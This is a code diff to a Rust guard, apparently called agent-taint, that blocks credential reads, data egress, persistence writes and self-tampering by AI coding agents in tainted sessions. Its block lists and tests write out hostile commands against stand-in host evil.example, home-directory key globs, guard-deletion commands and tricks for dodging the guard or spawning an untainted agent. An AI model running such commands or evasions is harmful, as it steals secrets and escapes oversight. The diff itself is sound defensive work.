@@ -417,7 +417,41 @@ pub fn default_policy_path() -> Result<PathBuf> {
         .join("policy.json"))
 }
 
-pub fn load_policy(path: &Path) -> Result<Policy> {
+pub fn fleet_policy_path_for(policy_path: &Path) -> PathBuf {
+    policy_path.with_file_name("fleet-policy.json")
+}
+
+/// Deep additive merge of a local policy JSON onto a signed fleet policy JSON.
+/// - Arrays are unioned (deduplicated, preserving fleet order then local additions).
+/// - Nested objects (e.g. `repo_profiles`) are merged recursively.
+/// - Scalar values explicitly present in `overlay` override `base`.
+pub fn merge_policy_json(base: &Value, overlay: &Value) -> Value {
+    match (base, overlay) {
+        (Value::Object(b_map), Value::Object(o_map)) => {
+            let mut merged = b_map.clone();
+            for (k, o_val) in o_map {
+                let next = match merged.get(k) {
+                    Some(b_val) => merge_policy_json(b_val, o_val),
+                    None => o_val.clone(),
+                };
+                merged.insert(k.clone(), next);
+            }
+            Value::Object(merged)
+        }
+        (Value::Array(b_arr), Value::Array(o_arr)) => {
+            let mut merged = b_arr.clone();
+            for item in o_arr {
+                if !merged.contains(item) {
+                    merged.push(item.clone());
+                }
+            }
+            Value::Array(merged)
+        }
+        (_, o_val) => o_val.clone(),
+    }
+}
+
+fn load_policy_raw(path: &Path) -> Result<Policy> {
     if !path.exists() {
         return Ok(Policy::default());
     }
@@ -425,6 +459,87 @@ pub fn load_policy(path: &Path) -> Result<Policy> {
     let p: Policy =
         serde_json::from_slice(&bytes).with_context(|| format!("parsing {}", path.display()))?;
     Ok(p)
+}
+
+/// Return true if sibling `cloud.json` marks this endpoint as a standalone agent (`kind: "agent"`).
+/// Standalone agents are strictly cloud-managed: local `policy.json` is ignored and local CLI mutations are refused.
+pub fn is_cloud_managed_agent(policy_path: &Path) -> bool {
+    let cloud_path = policy_path.with_file_name("cloud.json");
+    let Ok(raw) = fs::read_to_string(cloud_path) else {
+        return false;
+    };
+    serde_json::from_str::<Value>(&raw)
+        .ok()
+        .and_then(|v| v.get("kind").and_then(|k| k.as_str()).map(str::to_string))
+        .is_some_and(|k| k.eq_ignore_ascii_case("agent"))
+}
+
+/// Load the effective policy for `path`: if a sibling `fleet-policy.json` exists
+/// (written by `agent-taint sync`), load it as the base and additively merge `path`
+/// on top so local allowlists/overrides are never clobbered by fleet sync.
+/// For cloud-managed standalone agents (`cloud.json` `kind == "agent"`), local `policy.json`
+/// is ignored completely so only the Ed25519-signed fleet policy takes effect.
+pub fn load_policy(path: &Path) -> Result<Policy> {
+    let is_fleet_file = path
+        .file_name()
+        .and_then(|s| s.to_str())
+        .is_some_and(|n| n == "fleet-policy.json");
+    let fleet_path = fleet_policy_path_for(path);
+    let has_fleet = !is_fleet_file && fleet_path.exists();
+    if has_fleet && is_cloud_managed_agent(path) {
+        return load_policy_raw(&fleet_path);
+    }
+    let has_local = path.exists();
+
+    match (has_fleet, has_local) {
+        (false, false) => Ok(Policy::default()),
+        (false, true) => load_policy_raw(path),
+        (true, false) => load_policy_raw(&fleet_path),
+        (true, true) => {
+            let fleet_bytes = fs::read(&fleet_path)
+                .with_context(|| format!("reading {}", fleet_path.display()))?;
+            let fleet_val: Value = serde_json::from_slice(&fleet_bytes)
+                .with_context(|| format!("parsing {}", fleet_path.display()))?;
+            let local_bytes =
+                fs::read(path).with_context(|| format!("reading {}", path.display()))?;
+            let local_val: Value = serde_json::from_slice(&local_bytes)
+                .with_context(|| format!("parsing {}", path.display()))?;
+            let fleet: Policy = serde_json::from_value(fleet_val.clone())
+                .with_context(|| format!("parsing {}", fleet_path.display()))?;
+            let merged = merge_policy_json(&fleet_val, &local_val);
+            let mut p: Policy = serde_json::from_value(merged).with_context(|| {
+                format!(
+                    "merging {} with {}",
+                    fleet_path.display(),
+                    path.display()
+                )
+            })?;
+            apply_fleet_floor(&mut p, &fleet);
+            Ok(p)
+        }
+    }
+}
+
+/// Keep the fleet policy's enforcement switches as a floor under the merged policy: the local `policy.json`
+/// (which the CLI always writes with every switch spelled out) may be stricter than the fleet, never looser.
+fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
+    merged.audit_only = merged.audit_only && fleet.audit_only;
+    merged.strict_shell = merged.strict_shell || fleet.strict_shell;
+    merged.taint_all_mcp = merged.taint_all_mcp || fleet.taint_all_mcp;
+    merged.audit_omit_detail = merged.audit_omit_detail || fleet.audit_omit_detail;
+    // `false` here means "deny instead of ask", the stricter of the two.
+    merged.ask_on_git_push = merged.ask_on_git_push && fleet.ask_on_git_push;
+    if fleet.strict_shell {
+        for (repo, profile) in merged.repo_profiles.iter_mut() {
+            let fleet_says_off = fleet
+                .repo_profiles
+                .get(repo)
+                .is_some_and(|f| f.strict_shell == Some(false));
+            if profile.strict_shell == Some(false) && !fleet_says_off {
+                profile.strict_shell = None;
+            }
+        }
+    }
 }
 
 static TMP_SEQ: AtomicU64 = AtomicU64::new(0);
@@ -457,6 +572,12 @@ pub fn update_policy<F, T>(path: &Path, f: F) -> Result<T>
 where
     F: FnOnce(&mut Policy) -> Result<(bool, T)>,
 {
+    if is_cloud_managed_agent(path) {
+        anyhow::bail!(
+            "Refused: this endpoint is enrolled as a cloud-managed standalone agent (`kind: agent`). \
+             Local policy changes are disabled — manage allowlists and modes from the control plane."
+        );
+    }
     if let Some(parent) = path.parent() {
         fs::create_dir_all(parent).with_context(|| format!("creating {}", parent.display()))?;
     }
@@ -476,7 +597,7 @@ where
         .lock()
         .with_context(|| format!("locking {}", lock_path.display()))?;
 
-    let mut pol = load_policy(path)?;
+    let mut pol = load_policy_raw(path)?;
     let (changed, val) = f(&mut pol)?;
     if changed {
         save_policy(path, &pol)?;
@@ -664,6 +785,8 @@ const CREDENTIAL_PATH_PATTERNS: &[&str] = &[
     "~/.bws.config",
     "/.config/bitwarden cli/",
     "~/.config/bitwarden cli/",
+    "agent-taint/sync.env",
+    "agent-taint/device.key",
     "/etc/shadow",
     "id_rsa",
     "id_ed25519",
@@ -711,6 +834,30 @@ const PERSISTENCE_PATH_PATTERNS: &[&str] = &[
     "/bin/agent-taint",
     "/bin/agent-gate",
     "authorized_keys",
+];
+
+/// More paths where a write buys persistence or later code execution. Unlike `PERSISTENCE_PATH_PATTERNS` these
+/// are only checked for writes in a tainted session: reading or running from them (`~/.local/bin/tool`) is normal.
+const PERSISTENCE_WRITE_PATTERNS: &[&str] = &[
+    "/.ssh/",
+    "~/.ssh",
+    "/.gitconfig",
+    "/.config/git/",
+    "/.zshenv",
+    "/.zprofile",
+    "/.zlogin",
+    "/.bash_login",
+    "/.bash_logout",
+    "/.config/fish/",
+    "/.config/systemd/",
+    "/.config/autostart/",
+    "/.config/environment.d/",
+    "/.local/bin/",
+    ".git/hooks/",
+    "/.pam_environment",
+    "/.xprofile",
+    "/.envrc",
+    "/.npmrc",
 ];
 
 /// Shell commands that change a file named among their arguments.
@@ -772,6 +919,66 @@ fn matches_persistence_path(path: &str) -> bool {
         .any(|pat| lower.contains(pat))
 }
 
+fn matches_persistence_write_path(path: &str) -> bool {
+    if matches_persistence_path(path) {
+        return true;
+    }
+    let lower = path.to_ascii_lowercase();
+    PERSISTENCE_WRITE_PATTERNS
+        .iter()
+        .any(|pat| lower.contains(pat))
+}
+
+/// Credential directories named relative to the home directory (`cd ~ && cat .ssh/...`).
+fn is_relative_credential_dir(lower: &str) -> bool {
+    [".ssh", ".aws", ".gnupg", ".kube"]
+        .iter()
+        .any(|d| lower == *d || lower.strip_prefix(d).is_some_and(|rest| rest.starts_with('/')))
+}
+
+/// A shell wildcard over hidden paths under a home directory (`~/.s*h/id_*`): the shell expands it after the
+/// guard has looked, so it cannot be matched against the credential paths and is treated as one.
+fn is_home_dotpath_glob(lower: &str) -> bool {
+    let rest = if let Some(r) = lower.strip_prefix("${home}") {
+        r
+    } else if let Some(r) = lower.strip_prefix("$home") {
+        r
+    } else if let Some(r) = lower.strip_prefix('~') {
+        r
+    } else if lower.starts_with("/home/") || lower.starts_with("/root") || lower.starts_with("/users/")
+    {
+        lower
+    } else {
+        return false;
+    };
+    rest.contains("/.") && rest.contains(['*', '?', '[', '{'])
+}
+
+/// Whether `path` is the home directory or a directory above it: a recursive search from there reads
+/// every credential file under it without naming one.
+fn is_home_or_above(path: &str) -> bool {
+    let Ok(home) = std::env::var("HOME") else {
+        return false;
+    };
+    if home.is_empty() {
+        return false;
+    }
+    let trimmed = path.trim();
+    if trimmed == "~" || trimmed == "~/" {
+        return true;
+    }
+    let expanded = match trimmed.strip_prefix("~/") {
+        Some(rest) => format!("{home}/{rest}"),
+        None => trimmed.to_string(),
+    };
+    let p = Path::new(&expanded);
+    p.is_absolute() && Path::new(&home).starts_with(p)
+}
+
+fn is_search_tool(name_lower: &str) -> bool {
+    matches!(name_lower, "grep" | "grep_search" | "glob" | "find_by_name")
+}
+
 fn matches_untrusted_path(path: &str, policy: &Policy) -> bool {
     let lower = path.to_ascii_lowercase();
     if UNTRUSTED_PATH_PATTERNS
@@ -790,9 +997,12 @@ fn tokenize_shell(cmd: &str) -> Vec<String> {
     cmd.split(|c: char| c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')' | '`'))
         .filter(|s| !s.is_empty())
         .map(|s| {
-            s.trim_matches(|c| c == '"' || c == '\'')
+            s.chars()
+                .filter(|c| !matches!(c, '"' | '\'' | '\\'))
+                .collect::<String>()
                 .to_ascii_lowercase()
         })
+        .filter(|s| !s.is_empty())
         .collect()
 }
 
@@ -883,27 +1093,15 @@ fn split_shell_segments(cmd: &str) -> Vec<Vec<String>> {
 fn extract_gh_invocations(cmd: &str) -> Vec<Vec<String>> {
     let mut out = Vec::new();
     for seg in split_shell_segments(cmd) {
-        let mut idx = 0;
-        // Skip leading env assignments (FOO=bar) and wrappers like `command`
-        while idx < seg.len() {
-            let t = &seg[idx];
-            if t.contains('=') && !t.starts_with('-') {
-                idx += 1;
-                continue;
-            }
-            if t == "command" {
-                idx += 1;
-                continue;
-            }
-            break;
-        }
-        if idx < seg.len() {
-            let base = Path::new(&seg[idx])
+        // Leading env assignments (FOO=bar) and wrappers like `command` are skipped
+        let stripped = strip_segment_prefix(&seg);
+        if let Some(first) = stripped.first() {
+            let base = Path::new(first)
                 .file_name()
                 .and_then(|s| s.to_str())
-                .unwrap_or(&seg[idx]);
+                .unwrap_or(first);
             if base.eq_ignore_ascii_case("gh") {
-                out.push(seg[idx + 1..].to_vec());
+                out.push(stripped[1..].to_vec());
             }
         }
     }
@@ -1112,17 +1310,166 @@ fn evaluate_gh_api_args(args: &[String], policy: &Policy) -> GhApiVerdict {
     ))
 }
 
+/// Commands that only run another command, which is then what counts.
+const WRAPPER_COMMANDS: &[&str] = &[
+    "command", "builtin", "exec", "nohup", "time", "nice", "ionice", "setsid", "stdbuf", "sudo",
+    "doas", "env", "timeout", "chronic", "unbuffer",
+];
+
+/// The command a segment really runs: leading `VAR=value` assignments and wrappers (`nohup`, `env -u X`,
+/// `timeout 5`, `sudo -u u`, ...) with their own options are skipped.
 fn strip_segment_prefix(seg: &[String]) -> &[String] {
     let mut idx = 0;
     while idx < seg.len() {
         let t = &seg[idx];
-        if (t.contains('=') && !t.starts_with('-')) || t == "command" {
+        if t.contains('=') && !t.starts_with('-') {
             idx += 1;
             continue;
         }
-        break;
+        let base = Path::new(t)
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(t)
+            .to_ascii_lowercase();
+        if !WRAPPER_COMMANDS.contains(&base.as_str()) {
+            break;
+        }
+        idx += 1;
+        // The wrapper's own options, some of which take a value.
+        while idx < seg.len() && seg[idx].starts_with('-') {
+            let takes_value = matches!(
+                seg[idx].as_str(),
+                "-u" | "-n" | "-g" | "-k" | "-s" | "-C" | "-c" | "-i" | "-o" | "-e" | "-p"
+            );
+            idx += if takes_value { 2 } else { 1 };
+        }
+        if base == "timeout" && idx < seg.len() {
+            idx += 1; // the duration
+        }
     }
-    &seg[idx..]
+    &seg[idx.min(seg.len())..]
+}
+
+/// `cmd` followed by every command string it hands to a nested shell (`sh -c '...'`, `eval '...'`), one per
+/// line, so each check sees what the wrapper would run as well as the wrapper.
+fn with_nested_commands(cmd: &str) -> String {
+    let mut out = cmd.to_string();
+    let mut queue = vec![cmd.to_string()];
+    let mut rounds = 0;
+    while let Some(current) = queue.pop() {
+        rounds += 1;
+        if rounds > 16 {
+            break;
+        }
+        for seg in split_shell_segments(&current) {
+            let args = strip_segment_prefix(&seg);
+            let Some(first) = args.first() else { continue };
+            let base = Path::new(first)
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or(first)
+                .to_ascii_lowercase();
+            let inner = if matches!(base.as_str(), "sh" | "bash" | "zsh" | "dash" | "ksh" | "fish") {
+                args.iter()
+                    .position(|a| a.starts_with('-') && !a.starts_with("--") && a.contains('c'))
+                    .and_then(|i| args.get(i + 1))
+                    .cloned()
+            } else if base == "eval" {
+                Some(args[1..].join(" "))
+            } else {
+                None
+            };
+            if let Some(inner) = inner
+                && !inner.trim().is_empty()
+            {
+                out.push('\n');
+                out.push_str(&inner);
+                queue.push(inner);
+            }
+        }
+    }
+    out
+}
+
+/// A segment whose command name is only known when the shell runs it (`$a$b url`, `$(which x) ...`).
+fn shell_has_dynamic_command(cmd: &str) -> bool {
+    split_shell_segments(cmd).iter().any(|seg| {
+        strip_segment_prefix(seg)
+            .first()
+            .is_some_and(|w| w.contains('$') || w.contains('`'))
+    })
+}
+
+/// Agent CLIs: started from a shell they open a new session with no taint.
+const AGENT_CLIS: &[&str] = &[
+    "claude", "codex", "gemini", "opencode", "cursor-agent", "agy", "aider", "goose", "amp",
+];
+
+fn shell_launches_agent(cmd: &str) -> Option<String> {
+    for seg in split_shell_segments(cmd) {
+        let Some(first) = strip_segment_prefix(&seg).first() else {
+            continue;
+        };
+        let base = Path::new(first)
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(first)
+            .to_ascii_lowercase();
+        if AGENT_CLIS.contains(&base.as_str()) {
+            return Some(base);
+        }
+    }
+    None
+}
+
+/// `git config --global|--system` that sets a value (aliases, hooksPath, fsmonitor, credential helpers).
+fn shell_sets_global_git_config(cmd: &str) -> bool {
+    split_shell_segments(cmd).iter().any(|seg| {
+        segment_matches_command_pattern(seg, "git config")
+            && seg.iter().any(|a| a == "--global" || a == "--system")
+            && !seg.iter().any(|a| {
+                matches!(
+                    a.as_str(),
+                    "--get" | "--get-all" | "--get-regexp" | "--list" | "-l" | "--show-origin"
+                )
+            })
+    })
+}
+
+/// Options that make an otherwise read-only command run a program or write a file, so a `strict_shell`
+/// allowlist entry for the command must not cover them.
+fn segment_has_exec_or_write_flags(seg: &[String]) -> bool {
+    let args = strip_segment_prefix(seg);
+    let Some(first) = args.first() else {
+        return false;
+    };
+    let base = Path::new(first)
+        .file_name()
+        .and_then(|s| s.to_str())
+        .unwrap_or(first)
+        .to_ascii_lowercase();
+    let rest = &args[1..];
+    let any = |pred: &dyn Fn(&str) -> bool| rest.iter().any(|a| pred(a.as_str()));
+    match base.as_str() {
+        "find" => any(&|a| {
+            matches!(
+                a,
+                "-exec" | "-execdir" | "-ok" | "-okdir" | "-delete" | "-fprint" | "-fprint0"
+                    | "-fprintf" | "-fls"
+            )
+        }),
+        "git" => any(&|a| {
+            a == "-c"
+                || a.starts_with("--config-env")
+                || a.starts_with("--exec-path")
+                || a.starts_with("--output")
+                || a.starts_with("--upload-pack")
+                || a.starts_with("--ext-diff")
+        }),
+        "sort" => any(&|a| a == "-o" || a.starts_with("--output") || a.starts_with("--compress-program")),
+        "rg" => any(&|a| a.starts_with("--pre")),
+        _ => false,
+    }
 }
 
 fn segment_matches_command_pattern(seg: &[String], pattern: &str) -> bool {
@@ -1259,8 +1606,12 @@ fn shell_reads_credentials(cmd: &str, policy: &Policy) -> Option<&'static str> {
         {
             return Some("shell command decrypts secret material");
         }
-        if (segment_matches_command_pattern(&seg, "kubectl get secret")
-            || segment_matches_command_pattern(&seg, "kubectl get secrets"))
+        if bin.eq_ignore_ascii_case("kubectl")
+            && args.iter().any(|a| a == "get")
+            && args.iter().skip(1).any(|a| {
+                a.split(',')
+                    .any(|kind| kind.to_ascii_lowercase().starts_with("secret"))
+            })
             && args.iter().any(|a| {
                 a == "-o" || a.starts_with("-o") || a == "--output" || a.starts_with("--output=")
             })
@@ -1280,9 +1631,13 @@ fn shell_reads_credentials(cmd: &str, policy: &Policy) -> Option<&'static str> {
         }
     }
     if lower.contains("os.environ")
+        || lower.contains("os.getenv")
         || lower.contains("process.env")
+        || lower.contains("process['env']")
+        || lower.contains("process[\"env\"]")
         || cmd.contains("ENV[")
         || cmd.contains("ENV.")
+        || cmd.contains("ENVIRON")
     {
         return Some("inline script inspects process environment variables");
     }
@@ -1295,8 +1650,13 @@ fn shell_reads_credentials(cmd: &str, policy: &Policy) -> Option<&'static str> {
         if matches!(base, "printenv" | "env") && !lower.contains("env -u") {
             return Some("shell command dumps environment variables");
         }
-        if matches_credential_path_impl(tok, policy, true).is_some() {
+        if matches_credential_path_impl(tok, policy, true).is_some()
+            || is_relative_credential_dir(tok)
+        {
             return Some("shell command references sensitive credential path");
+        }
+        if is_home_dotpath_glob(tok) {
+            return Some("shell wildcard over hidden files in a home directory");
         }
     }
     if contains_secret_env_var(cmd) {
@@ -1322,15 +1682,15 @@ fn contains_secret_env_var(cmd: &str) -> bool {
                 let name = cmd[start..j].to_ascii_uppercase();
                 if name == "BW_SESSION"
                     || [
-                        "_TOKEN",
-                        "_SECRET",
-                        "_API_KEY",
-                        "_APIKEY",
-                        "_PASSWORD",
-                        "_PASSWD",
-                        "_PRIVATE_KEY",
-                        "_ACCESS_KEY",
-                        "_CREDENTIAL",
+                        "TOKEN",
+                        "SECRET",
+                        "API_KEY",
+                        "APIKEY",
+                        "PASSWORD",
+                        "PASSWD",
+                        "PRIVATE_KEY",
+                        "ACCESS_KEY",
+                        "CREDENTIAL",
                     ]
                     .iter()
                     .any(|s| name.contains(s))
@@ -1394,10 +1754,11 @@ fn shell_all_segments_allowed(cmd: &str, policy: &Policy) -> bool {
         return false;
     }
     segments.iter().all(|seg| {
-        policy.allow_commands.iter().any(|pat| {
-            let trimmed = pat.trim();
-            !trimmed.is_empty() && segment_matches_command_pattern(seg, trimmed)
-        })
+        !segment_has_exec_or_write_flags(seg)
+            && policy.allow_commands.iter().any(|pat| {
+                let trimmed = pat.trim();
+                !trimmed.is_empty() && segment_matches_command_pattern(seg, trimmed)
+            })
     })
 }
 
@@ -1612,6 +1973,59 @@ fn shell_has_network_egress(cmd: &str, policy: &Policy) -> Option<(String, Optio
             return Some((msg, blocked_host));
         }
     }
+    if tokens.iter().any(|t| t == "s_client")
+        && tokens.iter().any(|t| {
+            Path::new(t).file_name().and_then(|s| s.to_str()) == Some("openssl")
+        })
+    {
+        return Some((
+            "network egress command `openssl s_client` blocked in tainted session".to_string(),
+            None,
+        ));
+    }
+    for seg in split_shell_segments(cmd) {
+        let args = strip_segment_prefix(&seg);
+        let Some(first) = args.first() else { continue };
+        let is_git = Path::new(first).file_name().and_then(|s| s.to_str()) == Some("git");
+        if !is_git {
+            continue;
+        }
+        let mut hosts: Vec<String> = Vec::new();
+        for a in &args[1..] {
+            let host = extract_url_host(&a.to_ascii_lowercase()).or_else(|| {
+                // scp-like remote: user@host:path
+                let (left, right) = a.split_once(':')?;
+                let host = left.rsplit_once('@')?.1;
+                (!right.starts_with("//") && !host.is_empty() && !host.contains('/'))
+                    .then(|| host.to_ascii_lowercase())
+            });
+            if let Some(h) = host
+                && !hosts.contains(&h)
+            {
+                hosts.push(h);
+            }
+        }
+        let names_remote_op = args[1..]
+            .iter()
+            .any(|a| matches!(a.as_str(), "clone" | "ls-remote"));
+        if hosts.is_empty() && !names_remote_op {
+            continue; // uses the repository's configured remotes, or no network at all
+        }
+        if !hosts.is_empty() && hosts.iter().all(|h| host_is_allowed(h, policy)) {
+            continue;
+        }
+        let blocked = hosts
+            .into_iter()
+            .find(|h| !host_is_allowed(h, policy))
+            .filter(|h| is_valid_host(h));
+        let msg = match &blocked {
+            Some(h) => format!(
+                "network egress (`git`) to untrusted host `{h}` blocked in tainted session (if trusted, run `agent-taint allow-host add {h}`)"
+            ),
+            None => "network egress command `git` blocked in tainted session".to_string(),
+        };
+        return Some((msg, blocked));
+    }
     if let Some(why) = shell_has_denied_command(cmd, policy) {
         return Some((why, None));
     }
@@ -1653,6 +2067,12 @@ fn shell_modifies_persistence(cmd: &str) -> Option<&'static str> {
 /// A shell command that writes, moves or deletes an agent/guard config, hook, state or binary path
 /// (a write command naming it, `sed -i`/`perl -i` on it, or a `>`/`>>` redirect into it).
 fn shell_writes_guard_path(cmd: &str) -> Option<String> {
+    shell_writes_matching_path(cmd, matches_persistence_path)
+}
+
+/// The first path matching `is_guarded` that `cmd` writes, moves or deletes; the guards' own directories count
+/// by bare name too (`cd ~/.cache && rm -rf agent-taint`).
+fn shell_writes_matching_path(cmd: &str, is_guarded: fn(&str) -> bool) -> Option<String> {
     for seg in split_shell_segments(cmd) {
         let seg: Vec<String> = strip_segment_prefix(&seg)
             .iter()
@@ -1671,8 +2091,10 @@ fn shell_writes_guard_path(cmd: &str) -> Option<String> {
             let redirected = redirect_next || (tok.contains('>') && !target.is_empty());
             redirect_next = tok.ends_with('>');
             // With a `/` appended so the guarded directory itself counts (`rm -rf ~/.cache/agent-taint`).
-            let guarded =
-                matches_persistence_path(target) || matches_persistence_path(&format!("{target}/"));
+            let bare = target.trim_end_matches('/');
+            let guarded = is_guarded(target)
+                || is_guarded(&format!("{target}/"))
+                || (tok != first && matches!(bare, "agent-taint" | "agent-gate"));
             if guarded && (writer || redirected) {
                 return Some(target.to_string());
             }
@@ -1728,6 +2150,8 @@ fn guard_self_protection(inv: &ToolInvocation, name_lower: &str) -> Option<Decis
     if is_shell_tool(name_lower)
         && let Some(cmd) = extract_command(&inv.args)
     {
+        let cmd = with_nested_commands(cmd);
+        let cmd = cmd.as_str();
         if let Some(p) = shell_writes_guard_path(cmd) {
             return Some(Decision::ask(format!(
                 "agent-taint: changing agent/guard file `{p}` from the shell requires confirmation"
@@ -1743,26 +2167,18 @@ fn guard_self_protection(inv: &ToolInvocation, name_lower: &str) -> Option<Decis
 
 fn shell_weakens_agent_taint(cmd: &str) -> Option<&'static str> {
     for seg in split_shell_segments(cmd) {
-        let mut idx = 0;
-        while idx < seg.len() {
-            let t = &seg[idx];
-            if (t.contains('=') && !t.starts_with('-')) || t == "command" {
-                idx += 1;
-                continue;
-            }
-            break;
-        }
-        if idx >= seg.len() {
+        let stripped = strip_segment_prefix(&seg);
+        let Some(first) = stripped.first() else {
             continue;
-        }
-        let base = Path::new(&seg[idx])
+        };
+        let base = Path::new(first)
             .file_name()
             .and_then(|s| s.to_str())
-            .unwrap_or(&seg[idx]);
+            .unwrap_or(first);
         if !base.eq_ignore_ascii_case("agent-taint") {
             continue;
         }
-        let args = &seg[idx + 1..];
+        let args = &stripped[1..];
         let mut i = 0;
         // Skip global flags like --state-dir <dir> or --policy <path>
         while i < args.len() {
@@ -1856,7 +2272,7 @@ pub fn classify_secret_access(inv: &ToolInvocation, policy: &Policy) -> Option<S
     }
     if is_shell_tool(&name_lower)
         && let Some(cmd) = extract_command(&inv.args)
-        && let Some(why) = shell_reads_credentials(cmd, policy)
+        && let Some(why) = shell_reads_credentials(&with_nested_commands(cmd), policy)
     {
         return Some(why.to_string());
     }
@@ -1889,7 +2305,7 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
         if state.secrets_accessed
             && is_shell_tool(&name_lower)
             && let Some(cmd) = extract_command(&inv.args)
-            && let Some((why, host)) = shell_has_network_egress(cmd, policy)
+            && let Some((why, host)) = shell_has_network_egress(&with_nested_commands(cmd), policy)
         {
             return Decision::deny_host(
                 format!(
@@ -1940,12 +2356,26 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
                 ));
             }
         }
+        // A recursive search rooted at the home directory (or above it) reads credential files without naming one.
+        if is_search_tool(&name_lower) {
+            let paths = extract_paths(&inv.args);
+            let roots: Vec<&str> = if paths.is_empty() {
+                inv.cwd.as_deref().into_iter().collect()
+            } else {
+                paths
+            };
+            if let Some(root) = roots.into_iter().find(|p| is_home_or_above(p)) {
+                return Decision::deny(format!(
+                    "agent-taint: BLOCKED search across the home directory (`{root}` contains credential files; search inside the project instead){suffix}"
+                ));
+            }
+        }
     }
 
     // 2. Writes to persistence / agent config paths -> hard DENY
     if is_write_tool(&name_lower) {
         for p in extract_paths(&inv.args) {
-            if matches_persistence_path(p) {
+            if matches_persistence_write_path(p) {
                 return Decision::deny(format!(
                     "agent-taint: BLOCKED write to persistence/agent config `{p}`{suffix}"
                 ));
@@ -1979,7 +2409,8 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
 
     // 4. Shell commands while tainted
     if is_shell_tool(&name_lower) {
-        if let Some(cmd) = extract_command(&inv.args) {
+        let expanded = extract_command(&inv.args).map(with_nested_commands);
+        if let Some(cmd) = expanded.as_deref() {
             if let Some(why) = shell_reads_credentials(cmd, policy) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
             }
@@ -1991,6 +2422,26 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
             }
             if let Some(why) = shell_modifies_persistence(cmd) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
+            }
+            if let Some(p) = shell_writes_matching_path(cmd, matches_persistence_write_path) {
+                return Decision::deny(format!(
+                    "agent-taint: BLOCKED (shell write to persistence path `{p}`){suffix}"
+                ));
+            }
+            if shell_sets_global_git_config(cmd) {
+                return Decision::ask(format!(
+                    "agent-taint: changing global git configuration requires confirmation in tainted session{suffix}"
+                ));
+            }
+            if let Some(agent) = shell_launches_agent(cmd) {
+                return Decision::ask(format!(
+                    "agent-taint: starting `{agent}` from a tainted session would open a new, untainted agent session; requires confirmation{suffix}"
+                ));
+            }
+            if shell_has_dynamic_command(cmd) {
+                return Decision::ask(format!(
+                    "agent-taint: command name is built at run time and cannot be checked; requires confirmation in tainted session{suffix}"
+                ));
             }
             if let Some(why) =
                 shell_weakens_agent_taint(cmd).or_else(|| shell_weakens_agent_gate(cmd))
@@ -2009,7 +2460,8 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
             }
         }
         if policy.strict_shell {
-            let allowed = extract_command(&inv.args)
+            let allowed = expanded
+                .as_deref()
                 .is_some_and(|cmd| shell_all_segments_allowed(cmd, policy));
             if !allowed {
                 return Decision::ask(format!(
@@ -3001,4 +3453,262 @@ mod tests {
             );
         }
     }
+
+    #[test]
+    fn load_policy_additively_merges_fleet_and_local() {
+        let dir = std::env::temp_dir().join(format!(
+            "agent-taint-fleet-merge-{}",
+            std::process::id()
+        ));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let fleet_path = dir.join("fleet-policy.json");
+        let local_path = dir.join("policy.json");
+
+        fs::write(
+            &fleet_path,
+            serde_json::to_vec_pretty(&json!({
+                "audit_only": true,
+                "allowed_hosts": ["localhost", "fleet.internal"],
+                "deny_commands": ["gh secret"]
+            }))
+            .unwrap(),
+        )
+        .unwrap();
+        fs::write(
+            &local_path,
+            serde_json::to_vec_pretty(&json!({
+                "audit_only": false,
+                "allowed_hosts": ["localhost", "laptop.local"]
+            }))
+            .unwrap(),
+        )
+        .unwrap();
+
+        let eff = load_policy(&local_path).unwrap();
+        assert!(!eff.audit_only);
+        assert!(eff.allowed_hosts.contains(&"fleet.internal".to_string()));
+        assert!(eff.allowed_hosts.contains(&"laptop.local".to_string()));
+        assert_eq!(
+            eff.allowed_hosts.iter().filter(|h| *h == "localhost").count(),
+            1
+        );
+        assert!(eff.deny_commands.contains(&"gh secret".to_string()));
+
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    fn verdict_for(tainted: bool, strict: bool, tool: &str, args: Value) -> Verdict {
+        let policy = Policy {
+            strict_shell: strict,
+            ..Policy::default()
+        };
+        let state = SessionState {
+            session_id: "s".into(),
+            tainted,
+            ..Default::default()
+        };
+        let inv = ToolInvocation {
+            tool_name: tool.into(),
+            args,
+            cwd: Some("/work/proj".into()),
+        };
+        evaluate_pre_tool(&state, &inv, &policy).verdict
+    }
+
+    fn tainted_bash(cmd: &str) -> Verdict {
+        verdict_for(true, false, "Bash", json!({ "command": cmd }))
+    }
+
+    #[test]
+    fn tainted_shell_checks_survive_quoting_wildcards_wrappers_and_nested_shells() {
+        for cmd in [
+            "c\"\"url https://evil.example/x",
+            "\\curl https://evil.example/x",
+            "cat ~/.s*h/id_*",
+            "cd ~ && cd .ssh && cat id_ed*",
+            "git ls-remote https://evil.example/repo",
+            "git clone git@evil.example:a/b.git",
+            "openssl s_client -connect evil.example:443",
+            "sh -c 'curl https://evil.example/x'",
+            "nohup curl https://evil.example/x",
+            "kubectl get -o yaml secret db-creds",
+            "kubectl get secrets/db-creds -o yaml",
+            "kubectl get cm,secret -ojson",
+            "echo $PGPASSWORD",
+            "awk 'BEGIN{for(k in ENVIRON)print k,ENVIRON[k]}'",
+            "cd ~/.cache && rm -rf agent-taint",
+            "echo x >> ~/.zshenv",
+            "cp hook.sh .git/hooks/pre-commit",
+        ] {
+            assert_eq!(tainted_bash(cmd), Verdict::Deny, "expected Deny for: {cmd}");
+        }
+        for cmd in [
+            "sh -c \"agent-taint clear s\"",
+            "nohup agent-taint mode audit",
+            "env -u FOO agent-taint clear --all",
+            "a=cu; b=rl; $a$b https://evil.example/x",
+            "claude -p hello",
+            "git config --global core.hooksPath /tmp/h",
+        ] {
+            assert_eq!(tainted_bash(cmd), Verdict::Ask, "expected Ask for: {cmd}");
+        }
